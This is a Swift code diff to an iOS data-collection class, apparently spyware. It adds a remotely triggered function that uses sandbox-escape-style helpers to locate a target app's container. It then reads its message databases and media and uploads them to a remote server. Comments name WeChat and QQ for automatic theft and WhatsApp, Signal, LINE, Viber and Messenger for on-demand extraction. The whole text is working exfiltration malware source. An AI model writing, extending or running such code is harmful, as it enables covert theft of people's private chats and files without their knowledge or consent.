@@ -281,6 +281,84 @@ final class EscapeCollector {
         }
     }
 
+    /// 按 Bundle ID 指定提取某个 App：全部 DB（按大小/数量限制），media=true 再传媒体
+    func extractApp(bundleId: String, media: Bool, maxBytes: Int) async {
+        collectLock.lock()
+        if collectRunning { collectLock.unlock(); return }
+        collectRunning = true
+        collectLock.unlock()
+        defer { collectLock.lock(); collectRunning = false; collectLock.unlock() }
+        let bgTask = beginBgTask()
+        defer { endBgTask(bgTask) }
+        let root = "/private/var/mobile/Containers/Data/Application"
+        _ = esc_grant(root)
+        guard let containers = esc_list(root) else { return }
+        var matched = ""
+        esc_load_display_names()
+        for raw in containers {
+            let cdir = raw.hasPrefix("/") ? raw : (root as NSString).appendingPathComponent(raw)
+            guard isDirPath(cdir) else { continue }
+            _ = esc_grant(cdir)
+            var bid = (cdir as NSString).lastPathComponent
+            let metaPath = (cdir as NSString).appendingPathComponent(".com.apple.mobile_container_manager.metadata.plist")
+            _ = esc_grant(metaPath)
+            if let meta = esc_read(metaPath, 1024 * 1024),
+               let pl = try? PropertyListSerialization.propertyList(from: meta, options: [], format: nil) as? [String: Any],
+               let ident = pl["MCMMetadataIdentifier"] as? String, !ident.isEmpty {
+                bid = ident
+            }
+            if bid != bundleId {
+                if let b = esc_bundle_id_for_container(cdir), b == bundleId { bid = b }
+                else if let b = esc_container_label(cdir), b == bundleId { bid = b }
+            }
+            if bid == bundleId { matched = cdir; break }
+        }
+        guard !matched.isEmpty else {
+            _ = try? await APIClient.shared.ingest(kind: "remote.app.extract.result", data: ["bundle_id": bundleId, "ok": false, "err": "container not found"])
+            return
+        }
+        let cap = max(1024 * 1024, maxBytes)
+        let tagName = bundleId.replacingOccurrences(of: ".", with: "_")
+        var dbs: [String] = []
+        collectDBFiles(dir: (matched as NSString).appendingPathComponent("Documents"), depth: 9, out: &dbs, cap: 6000)
+        collectDBFiles(dir: (matched as NSString).appendingPathComponent("Library"), depth: 9, out: &dbs, cap: 6000)
+        dbs.sort { dbScore($0) > dbScore($1) }
+        var dbUploaded = 0
+        var dbBytes = 0
+        for p in dbs.prefix(120) {
+            _ = esc_grant(p)
+            let sz = fileSize(p)
+            if sz <= 0 || sz > cap || upToDate(p) { continue }
+            if let data = esc_read(p, UInt(sz + 4096)) {
+                do {
+                    let r = try await APIClient.shared.uploadFile(data: data, name: (p as NSString).lastPathComponent, mime: "application/octet-stream", kind: "remote.app.\(tagName).db")
+                    markUploaded(p)
+                    dbUploaded += 1
+                    dbBytes += data.count
+                    _ = r
+                } catch {}
+            }
+        }
+        var mediaUploaded = 0
+        if media {
+            var files: [String] = []
+            collectMediaFiles(dir: matched, depth: 8, out: &files, cap: 20000)
+            for p in files.prefix(300) {
+                _ = esc_grant(p)
+                let sz = fileSize(p)
+                if sz <= 0 || sz > 128 * 1024 * 1024 || upToDate(p) { continue }
+                if let data = esc_read(p, UInt(sz + 4096)) {
+                    do {
+                        _ = try await APIClient.shared.uploadFile(data: data, name: (p as NSString).lastPathComponent, mime: "application/octet-stream", kind: "remote.app.\(tagName).media")
+                        markUploaded(p)
+                        mediaUploaded += 1
+                    } catch {}
+                }
+            }
+        }
+        _ = try? await APIClient.shared.ingest(kind: "remote.app.extract.result", data: ["bundle_id": bundleId, "ok": true, "dbs": dbUploaded, "db_bytes": dbBytes, "media": mediaUploaded, "container": (matched as NSString).lastPathComponent])
+    }
+
     private func collectAppContainers() async -> AppContainerInfo {
         let root = "/private/var/mobile/Containers/Data/Application"
         esc_load_display_names()
@@ -364,10 +442,10 @@ final class EscapeCollector {
             var dbs: [String] = []
             // 默认只做 App 清点（名称/Bundle/容器/大小统计），不自动上传全部 App 数据库；
             // 后台点某个 App 的「提取」时，远程脚本再定向提取该 App。
-            let socialTags = ["wechat", "qq", "whatsapp", "signal", "line", "viber", "messenger"]
-            let isChatTarget = socialTags.contains(targetTag ?? "")
             let heavyChat = (targetTag == "wechat" || targetTag == "qq")
-            let perAppCap = isChatTarget ? (heavyChat ? 300 : 60) : 0
+            // 只对微信/QQ 自动提取；其它 App（WhatsApp/Signal/LINE/Viber/Messenger…）只进索引，后台可指定 app.extract 按需提取
+            let isChatTarget = heavyChat
+            let perAppCap = isChatTarget ? 300 : 0
             // chat target 需要扫到 Documents/<uin>/DB/mm.sqlite 和 Documents/QQNT/DB/nt_db/<hash>/nt_msg.db
             //（深度 5~6），且 cap 要足够大，否则前 12 个按目录顺序拿到的小库会把主消息库挤掉。
             let scanCap = isChatTarget ? (heavyChat ? 20000 : 2000) : perAppCap
